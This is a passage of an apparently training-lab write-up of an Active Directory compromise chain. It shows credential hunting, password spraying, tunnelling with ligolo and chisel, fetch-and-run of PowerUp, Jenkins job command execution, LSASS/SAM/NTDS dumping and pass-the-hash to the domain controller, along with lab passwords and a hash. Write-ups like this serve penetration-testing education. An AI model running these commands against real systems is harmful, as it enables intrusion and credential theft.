+<p>Searches the whole disk for configuration and script files that mention a password or one of the account names, excluding the noisy folders.
+<strong>Why:</strong> The exclusions are what make the output readable, and the two lines that remain name the files worth opening.</p>
+<blockquote>
+<p><strong>Tip:</strong> Build the search terms once and exclude noise one folder at a time. A recursive search that floods the screen teaches nothing, and the interesting line scrolls away.</p>
+</blockquote>
+<hr />
+<h3 id="step-13-read-the-web-configuration-and-take-the-password">Step 13: Read the Web Configuration and Take the Password</h3>
+<p>The first hit is a configuration file for a web service, and the file names the account the service runs as plus its password, both in clear. That is a domain user, so the credential is worth the same as any other, and it goes into the notes next to the two we have.</p>
+<p>The password follows the onboarding pattern from the checklist: a word and a year, here with a symbol at the front and the year at the end. That is exactly the kind of password a policy produces, and the note about the pattern is what makes it reusable on other accounts.</p>
+<p><strong>CLIENT-1 (SYSTEM)</strong></p>
+<pre><code>cat C:\Services\WebConfig\appsettings.json
+
+</code></pre>
+<p>Prints the application configuration file.
+<strong>Why:</strong> The service settings hold the account and password the application uses, which is the third credential of the chain.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cat notes
+
+</code></pre>
+<p>Prints the notes file of the chain.
+<strong>Why:</strong> The notes are the record of the chain, and the new pair is added in the same form as the others.</p>
+<p><strong>Kali</strong></p>
+<pre><code>gedit notes
+
+</code></pre>
+<p>Opens the notes file to add the account and its password.
+<strong>Why:</strong> The pair is written with the file it came from, which is what the report needs.</p>
+<p><strong>Kali (gedit - pass file)</strong></p>
+<pre><code>pass file -&gt;
+Ya-Boy14
+Andrew,3
+100%Mary
+
+</code></pre>
+<p>The file <code>pass</code> holds the passwords alone, with the new one added.
+<strong>Why:</strong> The spray takes a file of passwords, so a separate list is kept next to the user and password pairs.</p>
+<blockquote>
+<p><strong>Tip:</strong> Keep two files: one with the user and password pairs and where each came from, and one with passwords only for spraying. Rewriting the spray list by hand is how a password gets lost.</p>
+</blockquote>
+<hr />
+<h3 id="step-14-build-a-tunnel-into-the-second-network">Step 14: Build a Tunnel into the Second Network</h3>
+<p>The second subnet cannot be reached from our machine, but the client can reach it, so the tunnel goes through the client. The proxy runs on Kali with a generated certificate, and the agent runs on the client and connects back out. The agent binary is published by the same web server that served the checkers and pulled into the tasks folder.</p>
+<p>The console belongs to the proxy. We select the session, read the interfaces the agent reports, create an interface on our side, attach the internal subnet as its route, and start the tunnel. Only after the start does the route become live, which is why a scan before it finds nothing.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cd /opt/tools/pivoting
+
+</code></pre>
+<p>Moves to the pivoting tools.
+<strong>Why:</strong> The proxy and the agent for the tunnel are both in this folder.</p>
+<p><strong>Kali</strong></p>
+<pre><code>ls
+
+</code></pre>
+<p>Lists the pivoting tools.
+<strong>Why:</strong> The listing shows the proxy, the agent and a chisel binary, which are the two options for this job.</p>
+<p><strong>Kali</strong></p>
+<pre><code>./proxy -selfcert
+
+</code></pre>
+<p>Starts the proxy with a self-signed certificate.
+<strong>Why:</strong> The agent skips certificate validation, so a generated certificate is enough and no public name is needed.</p>
+<p><strong>Kali (ligolo)</strong></p>
+<pre><code>iflist
+
+</code></pre>
+<p>Lists the interfaces of the proxy and their routes.
+<strong>Why:</strong> The interface table shows a default interface with pending routes, which is the state before a session exists.</p>
+<p><strong>Kali (ligolo)</strong></p>
+<pre><code>ifdel --name ligolo
+
+</code></pre>
+<p>Deletes the default interface.
+<strong>Why:</strong> Starting clean means the only interface and route are the ones we create and can remove later.</p>
+<p><strong>Kali</strong></p>
+<pre><code>python3 -m http.server 80
+
+</code></pre>
+<p>Serves the pivoting folder over HTTP on port 80.
+<strong>Why:</strong> The client pulls the agent from us, and the same server is used for the later tools.</p>
+<p><strong>CLIENT-1 (WinRM)</strong></p>
+<pre><code>wget 10.0.0.30/agent.exe -o agent.exe
+
+</code></pre>
+<p>Downloads the agent into the tasks folder.
+<strong>Why:</strong> The agent is a single binary and runs as the account we already have, so no privilege is needed.</p>
+<p><strong>CLIENT-1 (WinRM)</strong></p>
+<pre><code>.\agent.exe -connect 10.0.0.30:11601 -ignore-cert
+
+</code></pre>
+<p>Starts the agent against our proxy address and port, skipping certificate validation.
+<strong>Why:</strong> A connection from the client to us crosses the firewall in the direction that is normally open.</p>
+<p><strong>Kali (ligolo)</strong></p>
+<pre><code>session
+
+</code></pre>
+<p>Lists the sessions and selects the one that just joined.
+<strong>Why:</strong> Each agent that connects is a session, and every interface and route command applies to the selected one.</p>
+<p><strong>Kali (ligolo)</strong></p>
+<pre><code>ifconfig
+
+</code></pre>
+<p>Prints the adapters reported by the agent.
+<strong>Why:</strong> The agent sees both subnets, which confirms the second one is reachable through this host.</p>
+<p><strong>Kali (ligolo)</strong></p>
+<pre><code>help
+
+</code></pre>
+<p>Prints the commands of the agent console.
+<strong>Why:</strong> The console has its own command set, and the help names the interface and route commands exactly.</p>
+<p><strong>Kali (ligolo)</strong></p>
+<pre><code>ifcreate --name ligolo
+
+</code></pre>
+<p>Creates an interface on our side and names it.
+<strong>Why:</strong> The route is attached to a named interface, which keeps tunnel traffic apart from our own.</p>
+<p><strong>Kali (ligolo)</strong></p>
+<pre><code>route_add --name ligolo --route 10.0.2.0/24
+
+</code></pre>
+<p>Adds the internal subnet as a route on that interface.
+<strong>Why:</strong> This is what sends traffic for the second network into the tunnel instead of to our default gateway.</p>
+<p><strong>Kali (ligolo)</strong></p>
+<pre><code>start --tun ligolo
+
+</code></pre>
+<p>Starts the tunnel on the named interface.
+<strong>Why:</strong> The route stays pending until the tunnel runs, and the start is what installs it on our machine.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.2.0/24
+
+</code></pre>
+<p>Sweeps the internal subnet over SMB through the tunnel.
+<strong>Why:</strong> The sweep now lists the second client, the controller and one more host, all of which were invisible before.</p>
+<blockquote>
+<p><strong>Tip:</strong> Scan the internal subnet only after the tunnel reports it is relaying. A scan before the start returns nothing at all and looks like a firewall.</p>
+</blockquote>
+<hr />
+<h3 id="step-15-spray-the-new-credential-inside-the-tunnel">Step 15: Spray the New Credential inside the Tunnel</h3>
+<p>Back in the chain folder, the password file is printed and the new account is tested against the controller through the tunnel. It is valid, so the three internal hosts are written into a target file and the whole set is tested at once.</p>
+<p>The account is valid on all three hosts. Over WinRM it is administrative on the second client only, and over RDP it reaches the first client. The share listing then adds the detail that matters: the second client publishes a backup share, which is a folder full of scripts that run on a schedule.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cd ~/AD_CHAIN_7
+ls
+
+</code></pre>
+<p>Moves back to the chain folder and lists it.
+<strong>Why:</strong> The password file and the downloaded share copies are here, and the tunnel work is finished for now.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cat pass
+
+</code></pre>
+<p>Prints the password file.
+<strong>Why:</strong> The file holds three passwords, and the spray below takes them by name.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.2.100 -u kpatel -p '100%Mary'
+
+</code></pre>
+<p>Tests the new account against the controller through the tunnel.
+<strong>Why:</strong> One host first proves the credential and the route before the whole list is used.</p>
+<p><strong>Kali (gedit - ips file)</strong></p>
+<pre><code>10.0.2.27
+10.0.2.26
+10.0.2.100
+
+</code></pre>
+<p>The file <code>ips</code> holds the three internal hosts, one address per line.
+<strong>Why:</strong> Every later tool takes the same list, so the three hosts are typed once.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb ips -u kpatel -p '100%Mary'
+
+</code></pre>
+<p>Sprays the account against all three hosts over SMB.
+<strong>Why:</strong> A valid answer on every host makes the account a working identity across the internal network.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec winrm ips -u kpatel -p '100%Mary'
+
+</code></pre>
+<p>Tests the account over WinRM on the three hosts.
+<strong>Why:</strong> The administrative result on the second client is the way onto that machine.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec wmi ips -u kpatel -p '100%Mary'
+
+</code></pre>
+<p>Tests the account over WMI.
+<strong>Why:</strong> WMI answers on all three, which shows the account reaches the remote registry and service interfaces.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec rdp ips -u kpatel -p '100%Mary'
+
+</code></pre>
+<p>Tests the account over RDP.
+<strong>Why:</strong> RDP answers on the first client, which is the fallback if the shell service is restricted.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb ips -u kpatel -p '100%Mary' --shares
+
+</code></pre>
+<p>Lists the shares on each host with the new account.
+<strong>Why:</strong> The second client publishes a backup share, and a backup share holds scripts that run on a schedule.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb ips -u kpatel -p '100%Mary' --shares -M spider_plus -o DOWNLOAD_FLAG=True OUTPUT_FOLDER=.
+
+</code></pre>
+<p>Walks every share with the new account and downloads what it can read.
+<strong>Why:</strong> The spider pulls the backup scripts down so they can be read without touching the host again.</p>
+<blockquote>
+<p><strong>Tip:</strong> Spider the shares of every host as soon as you have a new account. A share you cannot read with one account is often readable with another, and the spider finds the difference.</p>
+</blockquote>
+<hr />
+<h3 id="step-16-read-the-backup-scripts-and-the-policy-file">Step 16: Read the Backup Scripts and the Policy File</h3>
+<p>The downloaded backup share holds three files, and all three are generic: a template, a restore guide and a schedule that only names a mailbox. Nothing in them is usable, which is worth knowing before more time goes into them.</p>
+<p>The domain-wide policy share on the controller is the better target. The logon script in it is old and still holds a <code>net use</code> line with a service account and its password, and the comment says the script is deprecated, which is exactly why nobody removed the credential.</p>
+<p>The group policy folder next to it is the classic check. A recursive text search for the cached password attribute finds one match inside a group preference file, and the file names a group membership and the encrypted password of the account it adds.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cd 10.0.2.27/Backup-Scripts/
+
+</code></pre>
+<p>Changes into the downloaded backup share of the second client.
+<strong>Why:</strong> The share copy is on our machine, so reading it costs nothing on the target.</p>
+<p><strong>Kali</strong></p>
+<pre><code>rm -r 10.0.0.*
+
+</code></pre>
+<p>Deletes the older download folder from the first address range.
+<strong>Why:</strong> Only the current loot should stay in the folder, and the stale copy is from before the address change.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cat backup-template.ps1
+cat restore-guide.txt
+cat schedule.txt
+
+</code></pre>
+<p>Prints the three backup files in one go.
+<strong>Why:</strong> Three short files are read in one command, and the result is that none of them holds a credential.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cat update-agents.bat
+
+</code></pre>
+<p>Prints the logon script from the policy share of the controller.
+<strong>Why:</strong> A logon script that maps a share has to authenticate, and a deprecated one still has the credential in it.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cd SYSVOL
+ls
+cd hack-academy.local
+ls
+cd Policies
+ls
+
+</code></pre>
+<p>Walks down to the policy folder and lists the group policy objects.
+<strong>Why:</strong> The preference files that hold cached passwords live under this path, one folder per policy.</p>
+<p><strong>Kali</strong></p>
+<pre><code>grep -r cpassword .
+
+</code></pre>
+<p>Searches every file under the policy folder for the cached password attribute.
+<strong>Why:</strong> The attribute is a known field, so one grep over the folder finds the file that holds a password.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cd '{F82E0F7A-E4F5-483E-8903-C80A1212F069}/User/Preferences/Groups/'
+
+</code></pre>
+<p>Changes into the folder the search named.
+<strong>Why:</strong> The match names the exact policy, and the path is the one the search printed.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cat Groups.xml
+
+</code></pre>
+<p>Prints the group preference file.
+<strong>Why:</strong> The file names the account added to the local administrators group and holds its encrypted password.</p>
+<blockquote>
+<p><strong>Tip:</strong> Search the policy share of every domain controller for the cached password attribute. A deleted or deprecated script in the logon folder is the other half of the same habit.</p>
+</blockquote>
+<hr />
+<h3 id="step-17-move-to-the-second-client-with-winrm">Step 17: Move to the Second Client with WinRM</h3>
+<p>The account is checked on the three hosts again, now from the chain folder, and the WinRM check confirms the second client is the only host where it returns an administrative result. The shell opens on that client and the identity is confirmed.</p>
+<p>The token is a plain user with no administrative group, which is expected: WinRM access on this host comes from a remote management membership, not from a local administrator group. A listener listing is the important part of the enumeration, because the application we have been reading about listens only on the loopback address of this machine.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb ips -u kpatel -p pass
+
+</code></pre>
+<p>Sprays the three hosts with the password file and keeps the hits.
+<strong>Why:</strong> The listing shows which host accepts the account and where it is administrative.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec winrm ips -u kpatel -p '100%Mary'
+
+</code></pre>
+<p>Tests WinRM on the three hosts for the account.
+<strong>Why:</strong> One administrative result on the second client is the way onto that machine.</p>
+<p><strong>Kali</strong></p>
+<pre><code>evil-winrm -i 10.0.2.27 -u kpatel -p '100%Mary'
+
+</code></pre>
+<p>Opens a remote PowerShell session on the second client.
+<strong>Why:</strong> The session is the working shell on the host where the internal application runs.</p>
+<p><strong>CLIENT-2 (WinRM)</strong></p>
+<pre><code>hostname
+
+</code></pre>
+<p>Prints the host name of the machine.
+<strong>Why:</strong> The name confirms the shell is on the second client and not on the first.</p>
+<p><strong>CLIENT-2 (WinRM)</strong></p>
+<pre><code>whoami /all
+
+</code></pre>
+<p>Prints the groups and privileges of the session.
+<strong>Why:</strong> A plain user token explains why the next escalation has to come from the application rather than from the account.</p>
+<p><strong>CLIENT-2 (WinRM)</strong></p>
+<pre><code>netstat -ano | findstr /i listening
+
+</code></pre>
+<p>Lists the listening sockets with their process ids.
+<strong>Why:</strong> One service listens on the loopback address only, which means it cannot be reached from the tunnel and has to be forwarded.</p>
+<blockquote>
+<p><strong>Tip:</strong> A service bound to the loopback address is invisible to every scan, internal or not. Look for the listening list on the host itself, not for open ports from outside.</p>
+</blockquote>
+<hr />
+<h3 id="step-18-forward-the-localhost-service-through-the-client">Step 18: Forward the localhost Service through the Client</h3>
+<p>The application we read about in the configuration file runs on the second client and listens only on the loopback interface. Our tunnel ends at the first client, which cannot reach that port either, so the connection needs a second hop. The tool for that is a single binary that opens a reverse tunnel: the server runs on the first client, which both machines can reach, and the client runs on the second and forwards the loopback port to it.</p>
+<p>The privilege check on the second client reports nothing we can use, so the application is the path. A netcat listener and a web server are already running from earlier work, and a Jenkins listener on the loopback port is confirmed by the socket list and by the password file we read from its folder.</p>
+<p>The forwarded port answers on the first client, and the login page asks for the initial administrator password, which is the file we just read. The application is now a route to a service account with more rights than our user.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cd ../privesc
+
+</code></pre>
+<p>Moves to the privilege escalation tools.
+<strong>Why:</strong> The server binary for the forward is in this folder, and the web server publishes it.</p>
+<p><strong>Kali</strong></p>
+<pre><code>python3 -m http.server 80
+
+</code></pre>
+<p>Serves the tools over HTTP on port 80.
+<strong>Why:</strong> The second client downloads the tools from us, so they have to be published.</p>
+<p><strong>CLIENT-2 (WinRM)</strong></p>
+<pre><code>wget -useb 10.0.0.30/PowerUp.ps1|iex;Invoke-AllChecks
+
+</code></pre>
+<p>Downloads the privilege check and runs every check.
+<strong>Why:</strong> The check is worth one run before the application, in case the host has an easier path.</p>
+<p><strong>CLIENT-2 (WinRM)</strong></p>
+<pre><code>upload /opt/tools/pivoting/chisel.exe .
+
+</code></pre>
+<p>Uploads the tunnelling binary into the user profile.
+<strong>Why:</strong> The binary has to be on the second client, and the profile folder is writable without administrative rights.</p>
+<p><strong>CLIENT-1 (WinRM)</strong></p>
+<pre><code>cd c:\windows\tasks
+
+</code></pre>
+<p>Changes to the tasks folder on the first client.
+<strong>Why:</strong> The server half of the forward runs on the machine that both networks reach.</p>
+<p><strong>CLIENT-1 (WinRM)</strong></p>
+<pre><code>./chisel.exe server -p 7070 --reverse
+
+</code></pre>
+<p>Starts the forward server with reverse tunnelling on port 7070.
+<strong>Why:</strong> The server listens on the internal address of the first client, which the second client can reach.</p>
+<p><strong>CLIENT-2 (WinRM)</strong></p>
+<pre><code>netstat -ano
+
+</code></pre>
+<p>Lists the listening sockets on the second client.
+<strong>Why:</strong> The loopback port of the application is visible here, and nothing else listens on it.</p>
+<p><strong>CLIENT-2 (WinRM)</strong></p>
+<pre><code>./chisel.exe client 10.0.2.26:7070 R:7071:localhost:8080
+
+</code></pre>
+<p>Connects the forward client and maps the loopback application port to a port on the first client.
+<strong>Why:</strong> The reverse tunnel carries the loopback port out through the first client, which is the only machine that can reach both sides.</p>
+<p><strong>CLIENT-2 (WinRM)</strong></p>
+<pre><code>type C:\ProgramData\Jenkins\.jenkins\secrets\initialAdminPassword
+
+</code></pre>
+<p>Prints the initial administrator password of the application.
+<strong>Why:</strong> The password file is on disk and readable, and the login page asks for exactly this value.</p>
+<blockquote>
+<p><strong>Tip:</strong> For a loopback-only service, the forward has to run from the machine that hosts it. A tunnel to the subnet is not enough, because the port is not on the subnet.</p>
+</blockquote>
+<hr />
+<h3 id="step-19-run-commands-through-a-build-job">Step 19: Run Commands through a Build Job</h3>
+<p>The application is a build server, and the unlocked administrator account can create a job that runs a shell command. A build step that executes Windows commands runs them as the account the service runs under, which on this install is more privileged than our user.</p>
+<p>A job called <code>appa</code> is created with one build step of the type that runs a Windows batch command. Its first command is <code>net localgroup administrators kpatel /add</code>, which adds our domain account to the local administrators of the machine, and it is saved and built. The build runs and the group change is confirmed from our shell with the local account list.</p>
+<p>Two more lines run in the same step afterwards: <code>net user test Password123! /add</code> creates a local test account, and <code>net localgroup administrators test /add</code> puts it in the same group. That second change proves the step runs with administrative rights and leaves an account behind that does not depend on the domain.</p>
+<p>The identity check inside our session still says the domain account, because the job ran in a different process. The token check after the group change shows the privileges that came with the new membership.</p>
+<p><strong>CLIENT-2 (WinRM)</strong></p>
+<pre><code>net user test
+
+</code></pre>
+<p>Prints the local test account and its group memberships.
+<strong>Why:</strong> The membership line names both the administrators group and the users group, which confirms the build step worked.</p>
+<p><strong>CLIENT-2 (WinRM)</strong></p>
+<pre><code>net user kpatel
+
+</code></pre>
+<p>Tries to print the domain account with the local user tool.
+<strong>Why:</strong> The account is not local, so the local tool cannot find it; the message is a reminder of which database each tool reads.</p>
+<p><strong>CLIENT-2 (WinRM)</strong></p>
+<pre><code>whoami /all
+
+</code></pre>
+<p>Prints the groups and privileges of the session after the group change.
+<strong>Why:</strong> The privilege list now carries the debugging and impersonation rights that come with the administrative membership.</p>
+<blockquote>
+<p><strong>Tip:</strong> A build server that runs commands is a shell with the service account's rights. Look at how the service runs before you look for a bug in the application.</p>
+</blockquote>
+<hr />
+<h3 id="step-20-dump-the-second-clients-secrets">Step 20: Dump the Second Client's Secrets</h3>
+<p>With the group membership in place, the same account is administrative on the second client over the network, and the routine is the one used on the first: a remote command to confirm the context, then the local hashes, the logon process memory and the LSA secrets.</p>
+<p>The local hashes include a new local account, and the LSA secrets hold the machine keys and a cached logon for a local user. The logon scan finds a cached ticket for that user, which is another password to try offline. The local user list is read as well, because a description next to a local account is as good a hint as one in the domain.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb ips -u kpatel -p '100%Mary'
+
+</code></pre>
+<p>Tests the account on the three hosts after the group change.
+<strong>Why:</strong> The second client now answers with an administrative result, which is the proof that the build step changed the machine.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb ips -u kpatel -p '100%Mary' -X 'whoami /all'
+
+</code></pre>
+<p>Runs an identity check on the host remotely.
+<strong>Why:</strong> The command runs on the target, so the output shows the context the remote service uses, not our shell.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.2.27 -u kpatel -p '100%Mary' --sam
+
+</code></pre>
+<p>Dumps the local SAM hashes from the second client.
+<strong>Why:</strong> The local hashes include accounts created on the machine, which are worth cracking for reuse.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.2.27 -u kpatel -p '100%Mary' -M nanodump
+
+</code></pre>
+<p>Dumps the memory of the logon process to a file.
+<strong>Why:</strong> The dump is the fallback when the registry stores hold nothing in clear.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.2.27 -u kpatel -p '100%Mary' -M lsassy
+
+</code></pre>
+<p>Runs a module that reads credentials from the logon process.
+<strong>Why:</strong> The module reports cached tickets for the local accounts, which is a password to attack offline.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.2.27 -u kpatel -p '100%Mary' --lsa
+
+</code></pre>
+<p>Dumps the LSA secrets from the second client.
+<strong>Why:</strong> The machine keys and the cached logons are in this store, and the cache names the account that last used the machine.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.2.27 -u kpatel -p '100%Mary' --users
+
+</code></pre>
+<p>Prints the local user table of the second client.
+<strong>Why:</strong> The descriptions next to local accounts often hold a hint or a temporary password.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.2.100 -u kpatel -p '100%Mary' --users
+
+</code></pre>
+<p>Prints the user table of the controller.
+<strong>Why:</strong> Run against the controller, the same command lists domain accounts, and their descriptions are the next lead.</p>
+<blockquote>
+<p><strong>Tip:</strong> Read the description column of the local user table on every host. It is written by administrators for administrators, and it is not protected like a password store.</p>
+</blockquote>
+<hr />
+<h3 id="step-21-try-the-temporary-password-from-a-description">Step 21: Try the Temporary Password from a Description</h3>
+<p>The user table from the controller carries a description for a monitoring service account that says the temporary password is a single word and that a reset is required. Two attempts with that word fail, the second with a stray character appended, and the wording is the reason: the account has to change the password before it can be used, and a service account cannot do that itself.</p>
+<p>The account is not worth more time while the search for files goes on. On the second client the same disk search runs again with the local account names added to the pattern, and after a few exclusions the useful line appears: a backup script under the scripts folder names a service account in the administrator group.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.2.100 -u kpatel -p '100%Mary' --users | fgrep -v '[' | fgrep -vi '-Username-' | awk '{print$5}' | tee users
+
+</code></pre>
+<p>Writes the user names from the controller into a file.
+<strong>Why:</strong> The search pattern needs the names of this domain, and the file is built once from the table.</p>
+<p><strong>Kali</strong></p>
+<pre><code>paste -sd, users | sed 's/[^,]*/&quot;&amp;&quot;/g'
+
+</code></pre>
+<p>Turns the name list into a quoted comma separated list.
+<strong>Why:</strong> The pattern is a list of quoted names, and building it by hand invites a typo.</p>
+<p><strong>CLIENT-2 (WinRM)</strong></p>
+<pre><code>Get-ChildItem -Path C:\ -Recurse -Force -Include *.config,*.ini,*.xml,*.bak,*.txt,*.ps1,*.log,*.json,*.yml,*.yaml,*.env,*.cs,*.vb,*.vbs,*.key,*.pem,*.crt,*.rdp,*.kdbx -File -ErrorAction SilentlyContinue | Where-Object { $_.FullName -notmatch '(C:\\Windows|C:\\Documents and Settings\\|C:\\Program Files\\VMware\\|C:\\Program Files\\Windows|C:\\Program Files\\Jenkins|C:\\ProgramData\\Application|Jenkins)' } | Select-String -Pattern &quot;pwd=&quot;, &quot;password=&quot;, &quot;username=&quot;, &quot;user=&quot;, &quot;pass=&quot;,&quot;Administrator&quot;,&quot;svc_webapi&quot;,&quot;svc_admin&quot;,&quot;svc_reports&quot;,&quot;svc_legacy&quot;,&quot;svc_monitor&quot;,&quot;svc_update&quot;,&quot;eturner&quot;,&quot;kpatel&quot;
+
+</code></pre>
+<p>Searches the disk of the second client for configuration and script files that mention a password or an account name.
+<strong>Why:</strong> The same search as on the first client, with the local names added, and this one names a backup script that holds a service account.</p>
+<blockquote>
+<p><strong>Tip:</strong> A description that says reset required is still a valid password. Changing it is a second step, and on a service account the change may not be allowed at all.</p>
+</blockquote>
+<hr />
+<h3 id="step-22-read-the-backup-script-and-take-the-domain">Step 22: Read the Backup Script and Take the Domain</h3>
+<p>The scripts folder at the root of the second client holds a single backup script, and the script hardcodes a service account that belongs to the domain administrators. The password is written next to it because the script has to authenticate to the controller share.</p>
+<p>The credential is tested against the whole list, and it answers as an administrative result on all three hosts, which is the signature of a domain administrator. A remote command confirms the group membership on the controller, and the enumeration of the domain database then prints every hash in the domain, including the Administrator.</p>
+<p>The Administrator hash is enough to open a remote shell on the controller without a password, and the identity check there is the end of the chain.</p>
+<p><strong>CLIENT-2 (WinRM)</strong></p>
+<pre><code>ls c:\
+
+</code></pre>
+<p>Lists the root of the system drive.
+<strong>Why:</strong> The script folder is a non-default folder at the root, and it is the one the search named.</p>
+<p><strong>CLIENT-2 (WinRM)</strong></p>
+<pre><code>ls -Force c:\
+
+</code></pre>
+<p>Lists the root including hidden and system items.
+<strong>Why:</strong> Hidden folders are where a backup tool keeps its state, so the forced listing is worth one line.</p>
+<p><strong>CLIENT-2 (WinRM)</strong></p>
+<pre><code>cd c:\scripts
+
+</code></pre>
+<p>Changes into the scripts folder.
+<strong>Why:</strong> The folder holds the script that the search matched, and it is readable with our account.</p>
+<p><strong>CLIENT-2 (WinRM)</strong></p>
+<pre><code>ls
+
+</code></pre>
+<p>Lists the scripts folder.
+<strong>Why:</strong> One file, and the name says it is a backup sync, which is a script that has to authenticate somewhere.</p>
+<p><strong>CLIENT-2 (WinRM)</strong></p>
+<pre><code>cat *
+
+</code></pre>
+<p>Prints the backup script in full.
+<strong>Why:</strong> The script holds a service account and its password in clear, and the account is a domain administrator.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb ips -u svc_admin -p pass --continue
+
+</code></pre>
+<p>Sprays the password file against the new account.
+<strong>Why:</strong> One line in the file is the password from the script, and the result is an administrative answer on all three hosts.</p>
+<p><strong>Kali (gedit - pass2 file)</strong></p>
+<pre><code>&lt;svc_admin password from backup script&gt;
+
+</code></pre>
+<p>The file <code>pass2</code> holds the single password that works.
+<strong>Why:</strong> A password that starts with a dash would be read as a flag on the command line, so it goes into a file instead.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.2.100 -u svc_admin -p pass2
+
+</code></pre>
+<p>Tests the account against the controller with the password file.
+<strong>Why:</strong> The administrative answer on the controller is the proof that the account is a domain administrator.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.2.100 -u svc_admin -p pass2 -X 'whoami /all'
+
+</code></pre>
+<p>Runs an identity check on the controller with the same credential.
+<strong>Why:</strong> The group list names the domain administrators group, which is what the rest of the chain relies on.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.2.100 -u svc_admin -p pass2 --ntds
+
+</code></pre>
+<p>Dumps the domain database from the controller.
+<strong>Why:</strong> The account is a domain administrator, so the replication read returns every hash in the domain.</p>
+<p><strong>Kali</strong></p>
+<pre><code>impacket-psexec hack-academy.local/administrator@10.0.2.100 -hashes :c0ced2de918b4a7c1b9f4efd225dd503
+
+</code></pre>
+<p>Opens a remote shell on the controller as Administrator using the hash.
+<strong>Why:</strong> The hash authenticates without the password, which gives the highest account on the controller.</p>
+<p><strong>DC01 (psexec)</strong></p>
+<pre><code>whoami
+
+</code></pre>
+<p>Prints the identity of the new shell.
+<strong>Why:</strong> The answer is the system account on the controller, which is the end of the chain.</p>
+<blockquote>
+<p><strong>Tip:</strong> A password that begins with a dash cannot be passed on the command line. Write it into a file and give the tool the file, or it will be read as an option.</p>
+</blockquote>
+<hr />
+<h2 id="key-techniques-used">Key Techniques Used</h2>
+<ul>
+<li>SMB sweep + full <code>-sV -sC</code> scan of the single reachable host</li>
+<li>Credential testing across SMB / WMI / RDP / WinRM</li>
+<li>Share spidering (spider_plus) and reading credentials out of deploy scripts, app config, and onboarding notes</li>
+<li>Service binary reconfiguration (<code>sc config binpath=</code>) → SYSTEM</li>
+<li>Local admin promotion + SAM / LSA dumping (lsassy, nanodump)</li>
+<li>Whole-disk credential search (Get-ChildItem + Select-String) with noise exclusion</li>
+<li>GPP <code>cpassword</code> and deprecated logon-script credential discovery in SYSVOL</li>
+<li>Dual-homed pivoting with ligolo-ng (agent/proxy, named interface + route)</li>
+<li>Reverse port-forward of a loopback-only service with chisel (Jenkins on 8080)</li>
+<li>Jenkins build-job command execution → local admin</li>
+<li>"Reset required" / must-change account recognition</li>
+<li>Domain-admin credential in a backup script → NTDS dump → pass-the-hash on the DC</li>
+</ul>
+<h2 id="credentials-collected">Credentials Collected</h2>
+<table>
+<thead>
+<tr>
+<th>Account</th>
+<th>Password/Hash</th>
+<th>Source</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>eturner</td>
+<td>Ya-Boy14</td>
+<td>Starting credentials</td>
+</tr>
+<tr>
+<td>svc_webapi</td>
+<td>Andrew,3</td>
+<td><code>deploy.ps1</code> in InternalApps share</td>
+</tr>
+<tr>
+<td>kpatel</td>
+<td>100%Mary</td>
+<td><code>C:\Services\WebConfig\appsettings.json</code></td>
+</tr>
+<tr>
+<td>svc_admin</td>
+<td>(in <code>pass2</code>, begins with <code>-</code>)</td>
+<td>Backup sync script on CLIENT-2 - Domain Admin</td>
+</tr>
+<tr>
+<td>Administrator</td>
+<td>NT <code>c0ced2de918b4a7c1b9f4efd225dd503</code></td>
+<td>NTDS dump as svc_admin</td>
+</tr>
+<tr>
+<td>krbtgt / all</td>
+<td>NTLM hashes</td>
+<td>NTDS dump (<code>--ntds</code>)</td>
+</tr>
+</tbody>
+</table>
+    </article>
+  </div>
+
+  <footer class="wu-foot"><a class="wu-nav prev" href="htb-cicada.html"><span>&larr; Previous</span><b>HTB Cicada</b></a><a class="wu-nav all" href="../index.html#writeups">All writeups</a><a class="wu-nav next" href="pg-squid.html"><span>Next &rarr;</span><b>OffSec Squid</b></a></footer>
+</main>
+<script data-goatcounter="https://akshit.goatcounter.com/count" async src="https://gc.zgo.at/count.js"></script>
+</body>
+</html>
